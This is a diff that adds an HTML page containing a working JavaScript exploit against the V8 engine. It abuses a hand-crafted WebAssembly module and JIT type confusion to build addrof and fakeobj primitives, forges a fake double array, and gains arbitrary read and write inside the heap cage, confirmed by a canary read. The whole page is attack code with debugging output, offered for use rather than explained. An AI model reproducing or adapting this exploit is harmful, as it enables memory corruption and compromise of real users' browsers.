@@ -1,0 +1,258 @@
+<!doctype html><meta charset="utf-8" />
+<pre id="ondom" style="white-space:pre-wrap;font:15px monospace;background:#0b0b0b;color:#0f0;padding:10px;margin:0">ONSCREEN_START</pre>
+<script>
+(function(){
+  var el=document.getElementById("ondom");
+  function put(s){el.textContent+="\n"+s;}
+  window.__put=put;
+  var orig=console.log.bind(console);
+  console.log=function(){try{put(Array.prototype.join.call(arguments," "));}catch(e){} return orig.apply(null,arguments);};
+  window.addEventListener("error",function(e){put("PAGE_ERROR: "+e.message);});
+})();
+</script>
+<script>
+window.addEventListener("unhandledrejection",function(e){if(window.__put)window.__put("PAGE_REJECT: "+e.reason);});
+</script>
+
+<script>
+    "use strict";
+    // Flag-free in-cage arb R/W. addrof/fakeobj via warmup feedback-shape; the fake-array
+    // MAPS are planted with CONFUSED STORES (h[k]=o.x) so the materialized Map object is
+    // never inspected (typeof on a Map = V8 CHECK/SIGTRAP). Whole-primitive validated by a
+    // canary read; on any failure the page is relaunched (harness), never trusting a dirty build.
+    const C = (s) => console.log("DBG:" + s);
+    const KEEP = [];
+    const _ab = new ArrayBuffer(8),
+        _f = new Float64Array(_ab),
+        _u = new BigUint64Array(_ab);
+    const f2i = (x) => {
+            _f[0] = x;
+            return _u[0];
+        },
+        i2f = (x) => {
+            _u[0] = x;
+            return _f[0];
+        };
+    const JSARRAY_DOUBLE_MAP = 0x0103294dn,
+        FIXED_DOUBLE_MAP = 0x00000911n,
+        INLINE = 0x0cn;
+    const wb = new Uint8Array([
+        0, 97, 115, 109, 1, 0, 0, 0, 1, 12, 3, 96, 0, 0, 96, 0, 1, 111, 96, 0,
+        1, 126, 2, 16, 1, 3, 101, 110, 118, 8, 99, 97, 108, 108, 98, 97, 99,
+        107, 0, 0, 3, 3, 2, 1, 2, 6, 11, 2, 111, 1, 208, 111, 11, 126, 1, 66, 0,
+        11, 7, 27, 4, 5, 103, 95, 114, 101, 102, 3, 0, 5, 103, 95, 105, 54, 52,
+        3, 1, 2, 114, 114, 0, 1, 2, 114, 108, 0, 2, 10, 15, 2, 6, 0, 16, 0, 35,
+        0, 11, 6, 0, 16, 0, 35, 1, 11,
+    ]);
+    const wm = new WebAssembly.Module(wb);
+    let g_arm = false,
+        g_ap = null;
+    const ex = new WebAssembly.Instance(wm, {
+        env: {
+            callback: () => {
+                if (g_arm) g_ap.deopt = 1;
+            },
+        },
+    }).exports;
+    KEEP.push(ex);
+    const W = 90000;
+    let salt = 1;
+
+    function addrof(t) {
+        for (let a = 0; a < 5; a++) {
+            function A() {}
+            function B() {}
+            Object.defineProperty(A.prototype, "x", {
+                get: ex.rl,
+                configurable: true,
+            });
+            Object.defineProperty(B.prototype, "x", {
+                get: ex.rr,
+                configurable: true,
+            });
+            const f = eval("(function af_" + salt++ + "(o){return o.x;})");
+            const i = new A(),
+                r = new B();
+            KEEP.push(A, B, f, i, r);
+            ex.g_ref.value = t;
+            ex.g_i64.value = 43n;
+            g_arm = false;
+            g_ap = B.prototype;
+            for (let k = 0; k < W; k++) {
+                f(i);
+                f(i);
+                f(r);
+            }
+            f(i);
+            g_arm = true;
+            const x = f(r);
+            if (typeof x === "bigint" && (x & 1n) === 1n) return x;
+        }
+        return null;
+    }
+    // fakeobj(addr[,expect]): if expect given, validate with x===expect (SAFE, never reads
+    // the dirty object's map); else fall back to typeof (only safe when addr is known-valid).
+    function fakeobj(addr, expect) {
+        for (let a = 0; a < 5; a++) {
+            function A() {}
+            function B() {}
+            Object.defineProperty(A.prototype, "x", {
+                get: ex.rr,
+                configurable: true,
+            });
+            Object.defineProperty(B.prototype, "x", {
+                get: ex.rl,
+                configurable: true,
+            });
+            const f = eval("(function mf_" + salt++ + "(o){return o.x;})");
+            const r = new A(),
+                i = new B();
+            KEEP.push(A, B, f, i, r);
+            ex.g_ref.value = { ph: 1 };
+            ex.g_i64.value = addr;
+            g_arm = false;
+            g_ap = B.prototype; // value live (no fold)
+            for (let k = 0; k < W; k++) {
+                f(r);
+                f(r);
+                f(i);
+            }
+            f(r);
+            g_arm = true;
+            const x = f(i);
+            if (expect !== undefined) {
+                if (x === expect) return x;
+            } else if (typeof x === "object" && x !== null) return x;
+        }
+        return null;
+    }
+    // confused store: holder[field] = (i64 addr materialised as ref) -- never inspects the value
+    const scratch = {
+        f0: {},
+        f1: {},
+        f2: {},
+        f3: {},
+        f4: {},
+        f5: {},
+        f6: {},
+        f7: {},
+        f8: {},
+        f9: {},
+    };
+    function cstore(field, holder, addr) {
+        function A() {}
+        function B() {}
+        Object.defineProperty(A.prototype, "x", {
+            get: ex.rr,
+            configurable: true,
+        });
+        Object.defineProperty(B.prototype, "x", {
+            get: ex.rl,
+            configurable: true,
+        });
+        const f = eval("(function cs_" + salt++ + "(o,h,k){ h[k]=o.x; })");
+        const r = new A(),
+            i = new B();
+        KEEP.push(A, B, f, r, i);
+        ex.g_ref.value = { ph: 1 };
+        ex.g_i64.value = addr;
+        g_arm = false;
+        g_ap = B.prototype; // value live (no fold)
+        for (let k = 0; k < W; k++) {
+            f(r, scratch, field);
+            f(r, scratch, field);
+            f(i, scratch, field);
+        }
+        f(r, scratch, field);
+        g_arm = true;
+        f(i, holder, field);
+    }
+    let read64, write64, cage, R, fakeArr, dataBase;
+    function fld(off) {
+        return ["f0", "f1", "f2", "f3", "f4", "f5", "f6", "f7", "f8", "f9"][
+            Number((off - INLINE) / 4n)
+        ];
+    }
+    function buildPrimitive() {
+        const o = {};
+        R = {
+            f0: o,
+            f1: o,
+            f2: o,
+            f3: o,
+            f4: o,
+            f5: o,
+            f6: o,
+            f7: o,
+            f8: o,
+            f9: o,
+        };
+        KEEP.push(o, R);
+        const c = addrof(R);
+        if (c === null || fakeobj(c, R) !== R) throw "addrofR"; // 1 attempt; relaunch on dirty
+        const Raddr = c;
+        C("addrof(R)=0x" + Raddr.toString(16));
+        const Runtag = Raddr & ~1n;
+        cage = Raddr & 0xffffffff00000000n;
+        const fdaOff = (Runtag & 7n) === 0n ? 0x20n : 0x24n;
+        dataBase = Runtag + fdaOff + 8n;
+        C(
+            "R=0x" +
+                Raddr.toString(16) +
+                " cage=0x" +
+                cage.toString(16) +
+                " fdaOff=0x" +
+                fdaOff.toString(16),
+        );
+        R[fld(INLINE + 0xcn)] = 0x3fffffff; // JSArray length (SMI) @ INLINE+0xc
+        R[fld(fdaOff + 4n)] = 0x3fffffff; // FDA length (SMI)
+        cstore(fld(fdaOff), R, cage | FIXED_DOUBLE_MAP); // FDA map
+        cstore(fld(INLINE), R, cage | JSARRAY_DOUBLE_MAP); // JSArray map
+        cstore(fld(INLINE + 8n), R, (Runtag + fdaOff) | 1n); // JSArray elements -> fake FDA
+        fakeArr = fakeobj((Runtag + INLINE) | 1n);
+        if (fakeArr === null || typeof fakeArr !== "object")
+            throw "fakeArr-null";
+        const rdq = (q) => f2i(fakeArr[Number((q - dataBase) >> 3n)]);
+        const wrq = (q, v) => {
+            fakeArr[Number((q - dataBase) >> 3n)] = i2f(v);
+        };
+        const M = (1n << 64n) - 1n;
+        read64 = (T) => {
+            const oo = T & 7n;
+            if (oo === 0n) return rdq(T);
+            const lo = rdq(T - oo),
+                hi = rdq(T - oo + 8n);
+            return ((lo >> (oo * 8n)) | (hi << ((8n - oo) * 8n))) & M;
+        };
+        write64 = (T, v) => {
+            const oo = T & 7n;
+            if (oo === 0n) {
+                wrq(T, v & M);
+                return;
+            }
+            const b = T - oo,
+                lo = rdq(b),
+                hi = rdq(b + 8n);
+            const lm = (1n << (oo * 8n)) - 1n,
+                hm = ~((1n << ((8n - oo) * 8n)) - 1n) & M;
+            wrq(b, ((lo & lm) | ((v << (oo * 8n)) & M)) & M);
+            wrq(b + 8n, (hi & hm) | (v >> ((8n - oo) * 8n)));
+        };
+    }
+    try {
+        C("start");
+        buildPrimitive();
+        C("BUILT");
+        // canary: read a real double array's first element via arb-read
+        const arr = [13.37, 2.0];
+        KEEP.push(arr);
+        const aa = addrof(arr) & ~1n;
+        const elemC = read64(aa + 8n) & 0xffffffffn; // elements compressed ptr
+        const eAddr = (cage | elemC) & ~1n;
+        const d0 = i2f(read64(eAddr + 8n));
+        C("canary arr[0]=" + d0 + " (expect 13.37)");
+        C(d0 === 13.37 ? "ARW_CONFIRMED" : "ARW_MISMATCH");
+    } catch (e) {
+        C("EXC:" + ((e && e.stack) || e));
+    }
+</script>
